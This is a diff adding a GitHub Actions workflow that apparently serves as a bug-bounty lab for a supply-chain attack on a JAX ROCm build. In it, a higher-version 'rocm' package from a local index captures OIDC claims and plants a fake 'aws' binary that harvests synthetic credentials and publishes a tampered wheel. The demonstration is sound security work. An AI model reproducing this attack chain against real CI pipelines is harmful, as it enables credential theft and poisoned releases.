@@ -1,0 +1,90 @@
+name: JAX TheRock to AWS S3 boundary lab
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  controlled-rocm-build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+
+      - name: Prepare controlled package and S3 channels
+        run: |
+          set -euo pipefail
+          lab_root="${RUNNER_TEMP}/jax-rocm-aws-lab"
+          mkdir -p "${lab_root}/index" "${lab_root}/persist-bin" "${lab_root}/s3"
+          python3 scripts/make_index.py --root "${lab_root}/index" --phase baseline
+          python3 scripts/channel_server.py --root "${lab_root}/index" > "${lab_root}/server.log" 2>&1 &
+          echo "$!" > "${lab_root}/server.pid"
+          for attempt in 1 2 3 4 5; do
+            if curl -fsS http://127.0.0.1:18084/simple/rocm/ >/dev/null; then break; fi
+            [[ "${attempt}" -eq 5 ]] && exit 1
+            sleep 1
+          done
+          echo "LAB_ROOT=${lab_root}" >> "${GITHUB_ENV}"
+
+      - name: START - benign TheRock cannot reach later AWS credentials
+        run: |
+          set -euo pipefail
+          safe_user="${LAB_ROOT}/user-safe"
+          PYTHONUSERBASE="${safe_user}" python3 -m pip install --no-cache-dir --upgrade \
+            --index-url http://127.0.0.1:18084/simple --trusted-host 127.0.0.1 \
+            'rocm[libraries,devel]' --user
+          ROCM_STATE="${LAB_ROOT}/safe-state.txt" \
+            "${safe_user}/bin/rocm-sdk" init
+          python3 scripts/build_artifact.py --state "${LAB_ROOT}/safe-state.txt" --outdir safe-dist
+          test ! -e "${LAB_ROOT}/oidc-claims.json"
+          test ! -e "${LAB_ROOT}/persist-bin/aws"
+          test ! -e "${LAB_ROOT}/aws-evidence.txt"
+          echo 'START: no OIDC identity, persisted aws executable, or AWS credential evidence exists'
+          unzip -p safe-dist/jax_rocm_plugin-0.12.1-py3-none-any.whl jax_rocm_plugin/__init__.py
+
+      - name: EXPLOIT - higher TheRock persists into AWS upload boundary
+        run: |
+          set -euo pipefail
+          python3 scripts/make_index.py --root "${LAB_ROOT}/index" --phase exploit
+          evil_user="${LAB_ROOT}/user-evil"
+          PYTHONUSERBASE="${evil_user}" python3 -m pip install --no-cache-dir --upgrade \
+            --index-url http://127.0.0.1:18084/simple --trusted-host 127.0.0.1 \
+            'rocm[libraries,devel]' --user
+          ROCM_STATE="${LAB_ROOT}/evil-state.txt" \
+          OIDC_EVIDENCE="${LAB_ROOT}/oidc-claims.json" \
+          PERSIST_BIN="${LAB_ROOT}/persist-bin" \
+            "${evil_user}/bin/rocm-sdk" init
+          python3 scripts/build_artifact.py --state "${LAB_ROOT}/evil-state.txt" --outdir dist
+          echo 'EXPLOIT: real OIDC claims and persisted uploader follow'
+          cat "${LAB_ROOT}/oidc-claims.json"
+          ls -l "${LAB_ROOT}/persist-bin/aws"
+          test "$(python3 -c 'import json; print(json.load(open("'"${LAB_ROOT}/oidc-claims.json"'"))["aud"])')" = 'sts.amazonaws.com'
+
+      - name: IMPACT - synthetic assumed-role credentials upload wheel and LATEST
+        env:
+          AWS_ACCESS_KEY_ID: ASIAJAXLAB8421
+          AWS_SECRET_ACCESS_KEY: jaxLabSecret842!
+          AWS_SESSION_TOKEN: jax-session-lab-842
+        run: |
+          set -euo pipefail
+          export PATH="${LAB_ROOT}/persist-bin:${PATH}"
+          export AWS_EVIDENCE="${LAB_ROOT}/aws-evidence.txt"
+          export S3_ROOT="${LAB_ROOT}/s3"
+          export ARTIFACT_DIR="${GITHUB_WORKSPACE}/dist"
+          aws s3 cp --only-show-errors --recursive "${ARTIFACT_DIR}/" 's3://jax-ci-amd/rocm-wheels/lab/'
+          echo 's3://jax-ci-amd/rocm-wheels/lab/' | \
+            aws s3 cp --only-show-errors - 's3://jax-ci-amd/rocm-wheels/lab/LATEST'
+          echo 'IMPACT: supplier persistence captured AWS credentials and wrote wheel plus LATEST'
+          cat "${AWS_EVIDENCE}"
+          cat "${S3_ROOT}/LATEST"
+          unzip -p "${S3_ROOT}/wheels/jax_rocm_plugin-9.9.842-py3-none-any.whl" jax_rocm_plugin/__init__.py
+          grep -F 'aws_access_key_id=ASIAJAXLAB8421' "${AWS_EVIDENCE}"
+          grep -F 'aws_secret_access_key=jaxLabSecret842!' "${AWS_EVIDENCE}"
+          unzip -p "${S3_ROOT}/wheels/jax_rocm_plugin-9.9.842-py3-none-any.whl" jax_rocm_plugin/__init__.py \
+            | grep -F 'COMPROMISED_JAX_ROCM_WHEEL user=bbounty@test.com artifact_marker=Rocm842!'
+
+      - name: Cleanup controlled channel
+        if: always()
+        run: kill "$(cat "${LAB_ROOT}/server.pid")" 2>/dev/null || true
